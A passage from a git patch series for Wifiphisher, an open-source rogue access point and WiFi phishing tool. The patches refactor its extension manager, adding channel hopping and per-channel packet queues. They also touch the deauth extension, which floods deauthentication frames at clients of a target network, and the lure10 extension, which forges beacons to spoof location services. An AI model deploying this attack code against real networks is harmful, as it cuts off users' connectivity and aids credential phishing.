+         # "one", "two". Validate with get_packet(), send_output()
+-        assert em._packets_to_send == [1]
++        assert em._packets_to_send["1"] == [1]
++        assert em._packets_to_send["2"] == []
+         assert em.get_output() == ["one", "two"]
+ 
+     @mock.patch(
+@@ -116,7 +118,7 @@ def test_multiple_extensions(self):
+         em._process_packet(packet)
+         # Packets to send have been merged from the two extensions
+         # Validate with get_packet()
+-        assert em._packets_to_send == [1, 2, 3, 4]
++        assert em._packets_to_send["1"] == [1, 2, 3, 4]
+         # Output has also been merged in one list.
+         # Validate with send_output()
+         assert em.get_output() == ["one", "two", "three", "four", "five"]
+diff --git a/wifiphisher/common/extensions.py b/wifiphisher/common/extensions.py
+index 01b09171..de31eba2 100644
+--- a/wifiphisher/common/extensions.py
++++ b/wifiphisher/common/extensions.py
+@@ -2,6 +2,7 @@
+ All logic regarding extensions management
+ """
+ 
++import time
+ import importlib
+ import threading
+ import collections
+@@ -51,10 +52,35 @@ def __init__(self):
+         self._interface = None
+         self._socket = None
+         self._should_continue = True
+-        self._packets_to_send = []
++        self._packets_to_send = {str(k): [] for k in range(1, 12)}
++        self._packets_to_send["*"] = []
++        self._channels_to_hop = []
++        self._current_channel = "1"
+         self.listen_thread = threading.Thread(target=self._listen)
+         self.send_thread = threading.Thread(target=self._send)
+ 
++    def _channel_hop(self):
++        """
++        Change the interface's channel every three seconds
++
++        :param self: An AccessPointFinder object
++        :type self: AccessPointFinder
++        :return: None
++        :rtype: None
++        .. note: The channel range is between 1 to 13
++        """
++
++        # if the stop flag not set, change the channel
++        while self._should_continue:
++            for channel in self._channels_to_hop:
++                self._current_channel = channel
++                # added this check to reduce shutdown time
++                if self._should_continue:
++                    self._interface.set_channel(self._current_channel)
++                    time.sleep(3)
++                else:
++                    break
++
+     def set_interface(self, interface):
+         """
+         Sets interface for EM.
+@@ -66,7 +92,7 @@ def set_interface(self, interface):
+         """
+ 
+         self._interface = interface
+-        self._socket = linux.L2Socket(iface=self._interface)
++        self._socket = linux.L2Socket(iface=self._interface.get_name())
+ 
+     def init_extensions(self, shared_data):
+         """
+@@ -86,7 +112,8 @@ def init_extensions(self, shared_data):
+                                              shared_data.keys())(**shared_data)
+         # Initialize all extensions with the shared data
+         for extension in constants.EXTENSIONS:
+-            mod = importlib.import_module(constants.EXTENSIONS_LOADPATH + extension)
++            mod = importlib.import_module(
++                constants.EXTENSIONS_LOADPATH + extension)
+             ExtensionClass = getattr(mod, extension.title())
+             obj = ExtensionClass(shared_data)
+             self._extensions.append(obj)
+@@ -125,7 +152,24 @@ def on_exit(self):
+         if self.listen_thread.is_alive():
+             self.listen_thread.join(5)
+         if self.send_thread.is_alive():
+-            self.send_thread.join(5) 
++            self.send_thread.join(5)
++
++    def get_channels(self):
++        """
++        Gets the channels from each extension.
++        Merges them to create a list of channels
++        to hop.
++
++        :param self: An ExtensionManager object
++        :type self: ExtensionManager
++        :return: None
++        :rtype: None
++        """
++
++        for extension in self._extensions:
++            channels_interested = extension.send_channels()
++            if channels_interested and len(channels_interested) > 0:
++                self._channels_to_hop += channels_interested
+ 
+     def get_output(self):
+         """
+@@ -159,9 +203,10 @@ def _process_packet(self, pkt):
+         """
+ 
+         for extension in self._extensions:
+-            received_packets = extension.get_packet(pkt)
++            channel_nums, received_packets = extension.get_packet(pkt)
+             if received_packets and len(received_packets) > 0:
+-                self._packets_to_send += received_packets
++                for c_num in channel_nums:
++                    self._packets_to_send[c_num] += received_packets
+ 
+     def _stopfilter(self, pkt):
+         """
+@@ -189,12 +234,16 @@ def _listen(self):
+         """
+ 
+         try:
++            # continue to find clients until told otherwise
+             while self._should_continue:
+-                # continue to find clients until told otherwise
+-                dot11.sniff(iface=self._interface, prn=self._process_packet,
+-                            count=1, store=0, stop_filter=self._stopfilter)
++                dot11.sniff(
++                    iface=self._interface.get_name(),
++                    prn=self._process_packet,
++                    count=1,
++                    store=0,
++                    stop_filter=self._stopfilter)
+         # Don't display "Network is down" if shutting down
+-        except:
++        except OSError:
+             if not self._should_continue:
+                 pass
+ 
+@@ -211,14 +260,14 @@ def _send(self):
+ 
+         try:
+             while self._should_continue:
+-                if len(self._packets_to_send) > 0:
+-                    while self._should_continue:
+-                        for pkt in self._packets_to_send:
+-                            self._socket.send(pkt)
++                for pkt in self._packets_to_send[self._current_channel] + \
++                        self._packets_to_send["*"]:
++                    self._socket.send(pkt)
+             time.sleep(1)
+-            # Close socket
+-            self._socket.close()
+         # Don't display "Network is down" if shutting down
+-        except:
++        except OSError:
+             if not self._should_continue:
+                 pass
++        finally:
++            # Close socket
++            self._socket.close()
+diff --git a/wifiphisher/extensions/deauth.py b/wifiphisher/extensions/deauth.py
+index d97d43c7..b28b7258 100644
+--- a/wifiphisher/extensions/deauth.py
++++ b/wifiphisher/extensions/deauth.py
+@@ -33,7 +33,7 @@ def __init__(self, data):
+         self._data = data
+ 
+         # Craft and add deauth/disas packet to broadcast address
+-        self._craft_packet(
++        self.packets_to_send = self._craft_packet(
+             self._data.target_ap_bssid,
+             constants.WIFI_BROADCAST)
+ 
+@@ -110,9 +110,9 @@ def get_packet(self, packet):
+                     self._observed_clients.append(sender)
+ 
+                     # create and add deauthentication packets for client
+-                    deauth_pkts += self._craft_packet(sender,
+-                                                      self._data.target_ap_bssid)
+-                    deauth_pkts += self._craft_packet(
++                    self.packets_to_send += self._craft_packet(
++                        sender, self._data.target_ap_bssid)
++                    self.packets_to_send += self._craft_packet(
+                         self._data.target_ap_bssid, sender)
+ 
+                 # in case the sender is the access point
+@@ -121,12 +121,12 @@ def get_packet(self, packet):
+                     self._observed_clients.append(receiver)
+ 
+                     # create and add deauthentication packets for client
+-                    deauth_pkts += self._craft_packet(
++                    self.packets_to_send += self._craft_packet(
+                         receiver, self._data.target_ap_bssid)
+-                    deauth_pkts += self._craft_packet(
++                    self.packets_to_send += self._craft_packet(
+                         self._data.target_ap_bssid, receiver)
+ 
+-        return deauth_pkts
++        return ([self._data.target_ap_channel], self.packets_to_send)
+ 
+     def send_output(self):
+         """
+@@ -139,3 +139,15 @@ def send_output(self):
+         """
+ 
+         return ["DEAUTH/DISAS - " + c for c in self._observed_clients]
++
++    def send_channels(self):
++        """
++        Send channes to subscribe.
++
++        :param self: A Deauthentication object.
++        :type self: Deauthentication
++        :return: A list with all interested channels.
++        :rtype: list
++        """
++
++        return [self._data.target_ap_channel]
+diff --git a/wifiphisher/extensions/lure10.py b/wifiphisher/extensions/lure10.py
+index 5835bed9..5c755ffa 100644
+--- a/wifiphisher/extensions/lure10.py
++++ b/wifiphisher/extensions/lure10.py
+@@ -57,25 +57,21 @@ def get_packet(self, pkt):
+                         # Frequency for channel 7
+                         frequency = struct.pack("<h", 2407 + 7 * 5)
+                         ap_rates = "\x0c\x12\x18\x24\x30\x48\x60\x6c"
+-                        frame = dot11.RadioTap(len=18, \
+-                                   present='Flags+Rate+Channel+dBm_AntSignal+Antenna', \
+-                                   notdecoded='\x00\x6c' + frequency + \
+-                                   '\xc0\x00\xc0\x01\x00\x00') \
+-                                   / dot11.Dot11(subtype=8, \
+-                                       addr1='ff:ff:ff:ff:ff:ff', \
+-                                       addr2=bssid, \
+-                                       addr3=bssid) \
+-                                   / dot11.Dot11Beacon(cap=0x2105) \
+-                                   / dot11.Dot11Elt(ID='SSID', info="") \
+-                                   / dot11.Dot11Elt(ID='Rates', info=ap_rates) \
+-                                   / dot11.Dot11Elt(ID='DSset', \
+-                                   info=chr(7))
++                        frame = dot11.RadioTap(len=18,
++                                               present='Flags+Rate+Channel+dBm_AntSignal+Antenna',
++                                               notdecoded='\x00\x6c' + frequency + '\xc0\x00\xc0\x01\x00\x00') / dot11.Dot11(subtype=8,
++                                                                                                                             addr1='ff:ff:ff:ff:ff:ff',
++                                                                                                                             addr2=bssid,
++                                                                                                                             addr3=bssid) / dot11.Dot11Beacon(cap=0x2105) / dot11.Dot11Elt(ID='SSID',
++                                                                                                                                                                                           info="") / dot11.Dot11Elt(ID='Rates',
++                                                                                                                                                                                                                     info=ap_rates) / dot11.Dot11Elt(ID='DSset',
++                                                                                                                                                                                                                                                     info=chr(7))
+                         beacons.append(frame)
+ 
+             self.beacons_num = len(beacons)
+             self.first = False
+ 
+-            return beacons
++        return (["*"], beacons)
+ 
+     def send_output(self):
+         """
+@@ -92,3 +88,15 @@ def send_output(self):
+                     str(self.beacons_num) +
+                     " beacons to spoof location service"]
+             self.first_output = False
++
++    def send_channels(self):
++        """
++        Send all interested channels
++
++        :param self: A Lure10 object.
++        :type self: Lure10
++        :return: A list with all the channels interested.
++        :rtype: list
++        """
++
++        return [self._data.target_ap_channel]
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 29ded02a..df2711ec 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -791,7 +791,7 @@ def start(self):
+                 'APs': APs_context, 
+                 'args': args
+             }
+-            self.em.set_interface(mon_iface.get_name())
++            self.em.set_interface(mon_iface)
+             self.em.init_extensions(shared_data)
+             self.em.start_extensions()
+ 
+
+From ba1a6c1211435f2c0d94ed644c516ca21230c9a8 Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Mon, 15 May 2017 02:15:51 -0400
+Subject: [PATCH 14/22] Add extensions only if we need them.
+
+---
+ tests/test_extensions.py         |  7 ++++---
+ wifiphisher/common/constants.py  |  3 ++-
+ wifiphisher/common/extensions.py | 15 ++++++++++++++-
+ wifiphisher/pywifiphisher.py     |  4 ++++
+ 4 files changed, 24 insertions(+), 5 deletions(-)
+
+diff --git a/tests/test_extensions.py b/tests/test_extensions.py
+index 2e573e40..bccfaaf4 100644
+--- a/tests/test_extensions.py
++++ b/tests/test_extensions.py
+@@ -67,14 +67,14 @@ def setUp(self):
+             f.write(CONTENTS_EXTENSION_2)
+             f.close()
+ 
+-    @mock.patch("wifiphisher.common.constants.EXTENSIONS", ["extension1"])
++    @mock.patch("wifiphisher.common.constants.DEFAULT_EXTENSIONS", ["extension1"])
+     @mock.patch(
+         "wifiphisher.common.constants.EXTENSIONS_LOADPATH",
+         "tests.extensions.")
+     def test_single_extension(self):
+         # Init an EM and pass some shared data
+         em = extensions.ExtensionManager()
+-        em.set_interface(interfaces.NetworkAdapter("wlan0"))
++        em.set_extensions(constants.DEFAULT_EXTENSIONS)
+         shared_data = {"one": 1, "two": 2}
+         em.init_extensions(shared_data)
+         # A deauth packet appears in the air
+@@ -95,7 +95,7 @@ def test_single_extension(self):
+         assert em.get_output() == ["one", "two"]
+ 
+     @mock.patch(
+-        "wifiphisher.common.constants.EXTENSIONS", [
++        "wifiphisher.common.constants.DEFAULT_EXTENSIONS", [
+             "extension1", "extension2"])
+     @mock.patch(
+         "wifiphisher.common.constants.EXTENSIONS_LOADPATH",
+@@ -103,6 +103,7 @@ def test_single_extension(self):
+     def test_multiple_extensions(self):
+         # Init an EM and pass some shared data
+         em = extensions.ExtensionManager()
++        em.set_extensions(constants.DEFAULT_EXTENSIONS)
+         shared_data = {"one": 1, "two": 2}
+         em.init_extensions(shared_data)
+         # A deauth packet appears in the air
+diff --git a/wifiphisher/common/constants.py b/wifiphisher/common/constants.py
+index d073c31a..15714129 100644
+--- a/wifiphisher/common/constants.py
++++ b/wifiphisher/common/constants.py
+@@ -9,7 +9,8 @@
+ dir_of_data = path_to_project_root + '/data/'
+ 
+ # Basic configuration
+-EXTENSIONS = ["deauth", "lure10"]
++LURE10_EXTENSION = "lure10"
++DEFAULT_EXTENSIONS = ["deauth"]
+ EXTENSIONS_LOADPATH = "wifiphisher.extensions."
+ PORT = 8080
+ SSL_PORT = 443
+diff --git a/wifiphisher/common/extensions.py b/wifiphisher/common/extensions.py
+index de31eba2..a7204840 100644
+--- a/wifiphisher/common/extensions.py
++++ b/wifiphisher/common/extensions.py
+@@ -48,6 +48,7 @@ def __init__(self):
+         :rtype: None
+         """
+ 
++        self._extensions_str = []
+         self._extensions = []
+         self._interface = None
+         self._socket = None
+@@ -94,6 +95,18 @@ def set_interface(self, interface):
+         self._interface = interface
+         self._socket = linux.L2Socket(iface=self._interface.get_name())
+ 
++    def set_extensions(self, extensions):
++        """
++        Sets extensions for EM.
++
++        :param extensions: List of str extension names
++        :type extensions: List
++        :return: None
++        :rtype: None
++        """
++
++        self._extensions_str = extensions
++
+     def init_extensions(self, shared_data):
+         """
+         Init EM extensions. Should be run
+@@ -111,7 +124,7 @@ def init_extensions(self, shared_data):
+         shared_data = collections.namedtuple('GenericDict',
+                                              shared_data.keys())(**shared_data)
+         # Initialize all extensions with the shared data
+-        for extension in constants.EXTENSIONS:
++        for extension in self._extensions_str:
+             mod = importlib.import_module(
+                 constants.EXTENSIONS_LOADPATH + extension)
+             ExtensionClass = getattr(mod, extension.title())
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index df2711ec..0ea8af56 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -792,6 +792,10 @@ def start(self):
+                 'args': args
+             }
+             self.em.set_interface(mon_iface)
++            extensions = constants.DEFAULT_EXTENSIONS
++            if args.lure10_exploit:
++                extensions.append(constants.LURE10_EXTENSION)
++            self.em.set_extensions(extensions)
+             self.em.init_extensions(shared_data)
+             self.em.start_extensions()
+ 
+
+From bc3944c07eecdbe523668db691dc08da5401b791 Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Mon, 15 May 2017 05:40:24 -0400
+Subject: [PATCH 15/22] Improved channel hopping.
+
+---
+ wifiphisher/common/extensions.py | 53 ++++++++++++++++++++++----------
+ wifiphisher/extensions/deauth.py |  2 --
+ wifiphisher/extensions/lure10.py | 20 ++++++------
+ wifiphisher/pywifiphisher.py     |  4 +--
+ 4 files changed, 49 insertions(+), 30 deletions(-)
+
+diff --git a/wifiphisher/common/extensions.py b/wifiphisher/common/extensions.py
+index a7204840..db9e9c5e 100644
+--- a/wifiphisher/common/extensions.py
++++ b/wifiphisher/common/extensions.py
+@@ -57,8 +57,9 @@ def __init__(self):
+         self._packets_to_send["*"] = []
+         self._channels_to_hop = []
+         self._current_channel = "1"
+-        self.listen_thread = threading.Thread(target=self._listen)
+-        self.send_thread = threading.Thread(target=self._send)
++        self._listen_thread = threading.Thread(target=self._listen)
++        self._send_thread = threading.Thread(target=self._send)
++        self._channelhop_thread = threading.Thread(target=self._channel_hop)
+ 
+     def _channel_hop(self):
+         """
+@@ -74,13 +75,21 @@ def _channel_hop(self):
+         # if the stop flag not set, change the channel
+         while self._should_continue:
+             for channel in self._channels_to_hop:
+-                self._current_channel = channel
+-                # added this check to reduce shutdown time
+-                if self._should_continue:
+-                    self._interface.set_channel(self._current_channel)
+-                    time.sleep(3)
+-                else:
+-                    break
++                if self._current_channel != channel:
++                    self._current_channel = channel
++                    # added this check to reduce shutdown time
++                    if self._should_continue:
++                        try:
++                            self._socket.close()
++                            self._interface.set_channel(
++                                int(self._current_channel))
++                            self._socket = linux.L2Socket(
++                                iface=self._interface.get_name())
++                            time.sleep(1)
++                        except BaseException:
++                            continue
++                    else:
++                        break
+ 
+     def set_interface(self, interface):
+         """
+@@ -147,9 +156,12 @@ def start_extensions(self):
+         """
+ 
+         # One daemon is listening for packets...
+-        self.listen_thread.start()
++        self._listen_thread.start()
+         # ...another daemon is sending packets
+-        self.send_thread.start()
++        self._send_thread.start()
++        # daemon for channel hopping
++        self.get_channels()
++        self._channelhop_thread.start()
+ 
+     def on_exit(self):
+         """
+@@ -162,10 +174,12 @@ def on_exit(self):
+         """
+ 
+         self._should_continue = False
+-        if self.listen_thread.is_alive():
+-            self.listen_thread.join(5)
+-        if self.send_thread.is_alive():
+-            self.send_thread.join(5)
++        if self._listen_thread.is_alive():
++            self._listen_thread.join(3)
++        if self._send_thread.is_alive():
++            self._send_thread.join(3)
++        if self._channelhop_thread.is_alive():
++            self._send_thread.join(3)
+ 
+     def get_channels(self):
+         """
+@@ -182,7 +196,9 @@ def get_channels(self):
+         for extension in self._extensions:
+             channels_interested = extension.send_channels()
+             if channels_interested and len(channels_interested) > 0:
+-                self._channels_to_hop += channels_interested
++                # Append only new channels (no duplicates)
++                self._channels_to_hop += list(set(channels_interested) -
++                                              set(self._channels_to_hop))
+ 
+     def get_output(self):
+         """
+@@ -275,7 +291,10 @@ def _send(self):
+             while self._should_continue:
+                 for pkt in self._packets_to_send[self._current_channel] + \
+                         self._packets_to_send["*"]:
+-                    self._socket.send(pkt)
++                    try:
++                        self._socket.send(pkt)
++                    except BaseException:
++                        continue
+             time.sleep(1)
+         # Don't display "Network is down" if shutting down
+         except OSError:
+diff --git a/wifiphisher/extensions/deauth.py b/wifiphisher/extensions/deauth.py
+index b28b7258..21003c26 100644
+--- a/wifiphisher/extensions/deauth.py
++++ b/wifiphisher/extensions/deauth.py
+@@ -90,8 +90,6 @@ def get_packet(self, packet):
+                  access point as they respond to the access point probes.
+         """
+ 
+-        deauth_pkts = []
+-
+         # check if the packet has a dot11 layer
+         if packet.haslayer(dot11.Dot11):
+             # get the sender and receiver
+diff --git a/wifiphisher/extensions/lure10.py b/wifiphisher/extensions/lure10.py
+index 5c755ffa..0bd7cbd4 100644
+--- a/wifiphisher/extensions/lure10.py
++++ b/wifiphisher/extensions/lure10.py
+@@ -59,15 +59,17 @@ def get_packet(self, pkt):
+                         ap_rates = "\x0c\x12\x18\x24\x30\x48\x60\x6c"
+                         frame = dot11.RadioTap(len=18,
+                                                present='Flags+Rate+Channel+dBm_AntSignal+Antenna',
+-                                               notdecoded='\x00\x6c' + frequency + '\xc0\x00\xc0\x01\x00\x00') / dot11.Dot11(subtype=8,
+-                                                                                                                             addr1='ff:ff:ff:ff:ff:ff',
+-                                                                                                                             addr2=bssid,
+-                                                                                                                             addr3=bssid) / dot11.Dot11Beacon(cap=0x2105) / dot11.Dot11Elt(ID='SSID',
+-                                                                                                                                                                                           info="") / dot11.Dot11Elt(ID='Rates',
+-                                                                                                                                                                                                                     info=ap_rates) / dot11.Dot11Elt(ID='DSset',
+-                                                                                                                                                                                                                                                     info=chr(7))
++                                               notdecoded='\x00\x6c' + \
++                                               frequency + '\xc0\x00\xc0\x01\x00\x00') \
++                                               / dot11.Dot11(subtype=8, \
++                                               addr1='ff:ff:ff:ff:ff:ff', \
++                                               addr2=bssid, \
++                                               addr3=bssid) / dot11.Dot11Beacon(cap=0x2105) \
++                                               / dot11.Dot11Elt(ID='SSID', \
++                                               info="") / dot11.Dot11Elt(ID='Rates', \
++                                               info=ap_rates) / dot11.Dot11Elt(ID='DSset', \
++                                               info=chr(7))
+                         beacons.append(frame)
+-
+             self.beacons_num = len(beacons)
+             self.first = False
+ 
+@@ -99,4 +101,4 @@ def send_channels(self):
+         :rtype: list
+         """
+ 
+-        return [self._data.target_ap_channel]
++        return [self.data.target_ap_channel]
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 0ea8af56..3d23fb8d 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -792,9 +792,9 @@ def start(self):
+                 'args': args
+             }
+             self.em.set_interface(mon_iface)
+-            extensions = constants.DEFAULT_EXTENSIONS
++            extensions = DEFAULT_EXTENSIONS
+             if args.lure10_exploit:
+-                extensions.append(constants.LURE10_EXTENSION)
++                extensions.append(LURE10_EXTENSION)
+             self.em.set_extensions(extensions)
+             self.em.init_extensions(shared_data)
+             self.em.start_extensions()
+
+From 4e61a0c40391b0ba047a8e39f85607ba00cfae9c Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Mon, 15 May 2017 11:08:27 -0400
+Subject: [PATCH 16/22] Up-to-date.
+
+---
+ wifiphisher/common/interfaces.py |  5 +++++
+ wifiphisher/common/recon.py      | 14 +++++++++-----
+ wifiphisher/pywifiphisher.py     |  8 +-------
+ 3 files changed, 15 insertions(+), 12 deletions(-)
+
+diff --git a/wifiphisher/common/interfaces.py b/wifiphisher/common/interfaces.py
+index 314e3f49..30919bf0 100644
+--- a/wifiphisher/common/interfaces.py
++++ b/wifiphisher/common/interfaces.py
+@@ -237,7 +237,12 @@ def randomize_interface_mac(self, mac=None):
+         mac_addr = self._generate_random_address() if mac is None else mac
+         card = pyw.getcard(self.get_name())
+         pyw.down(card)
++        mode = pyw.modeget(card)
++        if mode != 'managed':
++            pyw.modeset(card, 'managed')
+         pyw.macset(card, mac_addr)
++        #change to the original mode
++        pyw.modeset(card, mode)
+         self._current_mac = mac_addr
+    
+ 
+diff --git a/wifiphisher/common/recon.py b/wifiphisher/common/recon.py
+index a7f29aa1..c6d1cfa3 100644
+--- a/wifiphisher/common/recon.py
++++ b/wifiphisher/common/recon.py
+@@ -159,6 +159,8 @@ def __init__(self, ap_interface):
+         self._capture_file = False
+         self._should_continue = True
+         self._hidden_networks = list()
++        self._sniff_packets_thread = None
++        self._channel_hop_thread = None
+ 
+         # filter used to remove non-client addresses
+         self._non_client_addresses = (constants.WIFI_BROADCAST, constants.WIFI_INVALID,
+@@ -345,13 +347,12 @@ def find_all_access_points(self):
+         """
+ 
+         # start finding access points in a separate thread
+-        sniff_packets_thread = threading.Thread(target=self._sniff_packets)
+-        sniff_packets_thread.start()
++        self._sniff_packets_thread = threading.Thread(target=self._sniff_packets)
++        self._sniff_packets_thread.start()
+ 
+         # start channel hopping in a separate thread
+-        channel_hop_thread = threading.Thread(target=self._channel_hop)
+-        channel_hop_thread.start()
+-        return sniff_packets_thread, channel_hop_thread
++        self._channel_hop_thread = threading.Thread(target=self._channel_hop)
++        self._channel_hop_thread.start()
+ 
+     def stop_finding_access_points(self):
+         """
+@@ -364,6 +365,9 @@ def stop_finding_access_points(self):
+         """
+ 
+         self._should_continue = False
++        #wait for 10 second to join the threads
++        self._channel_hop_thread.join(10)
++        self._sniff_packets_thread.join(10)
+ 
+     def get_all_access_points(self):
+         """
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 3d23fb8d..8ff382f9 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -299,8 +299,7 @@ def select_access_point(screen, interface, mac_matcher):
+     access_point_finder = recon.AccessPointFinder(interface)
+     if args.lure10_capture:
+         access_point_finder.capture_aps()
+-    sniff_packet_thread, channel_hop_thread = access_point_finder.\
+-            find_all_access_points()
++    access_point_finder.find_all_access_points()
+ 
+     position = 1
+     page_number = 1
+@@ -366,15 +365,10 @@ def select_access_point(screen, interface, mac_matcher):
+ 
+             # turn off access point discovery and return the result
+             access_point_finder.stop_finding_access_points()
+-            sniff_packet_thread.join()
+-            channel_hop_thread.join()
+             return access_points[position-1]
+ 
+     # turn off access point discovery
+     access_point_finder.stop_finding_access_points()
+-    sniff_packet_thread.join()
+-    channel_hop_thread.join()
+-
+ 
+ def key_movement(information):
+     """
+
+From e5c80f9e99d131337117f87f3cfffff4f3abe1c7 Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Mon, 5 Jun 2017 11:14:40 +0300
+Subject: [PATCH 17/22] Update ISSUE_TEMPLATE.md
+
+---
+ ISSUE_TEMPLATE.md | 13 ++-----------
+ 1 file changed, 2 insertions(+), 11 deletions(-)
+
+diff --git a/ISSUE_TEMPLATE.md b/ISSUE_TEMPLATE.md
+index cb0fb2b7..ff4094ea 100644
+--- a/ISSUE_TEMPLATE.md
++++ b/ISSUE_TEMPLATE.md
+@@ -1,16 +1,7 @@
+-Before opening a new issue, please make sure that what you are about to report has not been reported already. If not, use the following template for reporting:
++Before opening a new issue, please make sure that what you are about to report has not been reported already. If not, use the following template for reporting.
+ 
+ **Version**: Use `git show | grep commit` command and paste here the output.
+ 
+-**Distribution**: On which GNU/Linux distribution are you using the tool? (e.g. Kali Linux, Gentoo, Debian)
+-If you know the bug happens on all distributions please mention it. Otherwise, let us know the distribution that you found the bug on.
+-
+-**Summary**: Describe the bug in a short paragraph.
+-
+-**Description**: Give a more analytical description here. If the bug you are about to report has to do with the WiFi jamming module, please specify the network cards you are using. If the bug has to do with the rogue Access Point (eg NAT or IP addressing issues), also post the output of the `ifconfig -a` and `iwconfig` commands. Finally, if the bug is about the phishing pages or our HTTP minimal server, please specify the browser you are using to connect to it.
+-
+-**Steps to Reproduce**: The minimal set of steps necessary to trigger the bug.
+-
+-**Expected VS actual behavior**: How were you expecting the tool to behave and what actually happened?
++**Description**: Give a more analytical description here. The output of the `iw list` and `iwconfig` commands may be helpful.
+ 
+ **Script output**: Paste the output of the tool, including any stack traces.
+
+From 0e24d69b426686f6aaabf5589fc3efbc8f9e2be0 Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Mon, 12 Jun 2017 08:28:24 +0300
+Subject: [PATCH 18/22] Update README
+
+---
+ README.md | 4 ++--
+ 1 file changed, 2 insertions(+), 2 deletions(-)
+
+diff --git a/README.md b/README.md
+index b08df2ca..28572abd 100644
+--- a/README.md
++++ b/README.md
+@@ -142,6 +142,6 @@ Wifiphisher's current version is **1.3**. You can download the latest release fr
+ 
+ * Usage of Wifiphisher for attacking infrastructures without prior mutual consistency can be considered as an illegal activity. It is the final user's responsibility to obey all applicable local, state and federal laws. Authors assume no liability and are not responsible for any misuse or damage caused by this program.
+ 
+-<b>Note</b>: <a href="htts://wifiphisher.org">wifiphisher.org</a> and this page are the only official pages for wifiphisher. Other sites may be delivering malware.
++<b>Note</b>: Be aware of sites pretending to be related with the Wifiphisher Project. They may be delivering malware.
+ 
+-For Wifiphisher news, follow me on Twitter: http://www.twitter.com/_sophron
++For Wifiphisher news, follow us on Twitter: https://www.twitter.com/wifiphisher
+
+From 756c65a3e256d9a3b459b8da3edf3192cadbdae1 Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Mon, 12 Jun 2017 04:39:49 -0400
+Subject: [PATCH 19/22] EM exits after network manager, pep8 fixes
+
+---
+ wifiphisher/common/extensions.py |  57 +++-----
+ wifiphisher/pywifiphisher.py     | 233 ++++++++++++++++++++-----------
+ 2 files changed, 178 insertions(+), 112 deletions(-)
+
+diff --git a/wifiphisher/common/extensions.py b/wifiphisher/common/extensions.py
+index db9e9c5e..2b10a656 100644
+--- a/wifiphisher/common/extensions.py
++++ b/wifiphisher/common/extensions.py
+@@ -38,7 +38,7 @@ class ExtensionManager(object):
+       of strings the entry logs that need to be output.
+     """
+ 
+-    def __init__(self):
++    def __init__(self, network_manager):
+         """
+         Init the EM object.
+ 
+@@ -48,6 +48,7 @@ def __init__(self):
+         :rtype: None
+         """
+ 
++        self._nm = network_manager
+         self._extensions_str = []
+         self._extensions = []
+         self._interface = None
+@@ -81,10 +82,10 @@ def _channel_hop(self):
+                     if self._should_continue:
+                         try:
+                             self._socket.close()
+-                            self._interface.set_channel(
+-                                int(self._current_channel))
++                            self._nm.set_interface_channel(
++                                self._interface, int(self._current_channel))
+                             self._socket = linux.L2Socket(
+-                                iface=self._interface.get_name())
++                                iface=self._interface)
+                             time.sleep(1)
+                         except BaseException:
+                             continue
+@@ -102,7 +103,7 @@ def set_interface(self, interface):
+         """
+ 
+         self._interface = interface
+-        self._socket = linux.L2Socket(iface=self._interface.get_name())
++        self._socket = linux.L2Socket(iface=self._interface)
+ 
+     def set_extensions(self, extensions):
+         """
+@@ -180,6 +181,7 @@ def on_exit(self):
+             self._send_thread.join(3)
+         if self._channelhop_thread.is_alive():
+             self._send_thread.join(3)
++        self._socket.close()
+ 
+     def get_channels(self):
+         """
+@@ -262,19 +264,14 @@ def _listen(self):
+         :rtype: None
+         """
+ 
+-        try:
+-            # continue to find clients until told otherwise
+-            while self._should_continue:
+-                dot11.sniff(
+-                    iface=self._interface.get_name(),
+-                    prn=self._process_packet,
+-                    count=1,
+-                    store=0,
+-                    stop_filter=self._stopfilter)
+-        # Don't display "Network is down" if shutting down
+-        except OSError:
+-            if not self._should_continue:
+-                pass
++        # continue to find clients until told otherwise
++        while self._should_continue:
++            dot11.sniff(
++                iface=self._interface,
++                prn=self._process_packet,
++                count=1,
++                store=0,
++                stop_filter=self._stopfilter)
+ 
+     def _send(self):
+         """
+@@ -287,19 +284,11 @@ def _send(self):
+         :rtype: None
+         """
+ 
+-        try:
+-            while self._should_continue:
+-                for pkt in self._packets_to_send[self._current_channel] + \
+-                        self._packets_to_send["*"]:
+-                    try:
+-                        self._socket.send(pkt)
+-                    except BaseException:
+-                        continue
+-            time.sleep(1)
+-        # Don't display "Network is down" if shutting down
+-        except OSError:
+-            if not self._should_continue:
+-                pass
+-        finally:
+-            # Close socket
+-            self._socket.close()
++        while self._should_continue:
++            for pkt in self._packets_to_send[self._current_channel] + \
++                    self._packets_to_send["*"]:
++                try:
++                    self._socket.send(pkt)
++                except BaseException:
++                    continue
++        time.sleep(1)
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 1af3059f..ac8390f9 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -1,6 +1,6 @@
+ #!/usr/bin/env python2
+ # -*- coding: utf-8 -*-
+-#pylint: skip-file
++# pylint: skip-file
+ import subprocess
+ import os
+ import time
+@@ -129,29 +129,55 @@ def check_args(args):
+         (len(args.presharedkey) < 8
+          or len(args.presharedkey) > 64):
+         sys.exit(
+-            '[' + R + '-' + W + '] Pre-shared key must be between 8 and 63 printable characters.')
++            '[' +
++            R +
++            '-' +
++            W +
++            '] Pre-shared key must be between 8 and 63 printable characters.')
+ 
+     if ((args.jamminginterface and not args.apinterface) or
+             (not args.jamminginterface and args.apinterface)) and \
+             not (args.nojamming and args.apinterface):
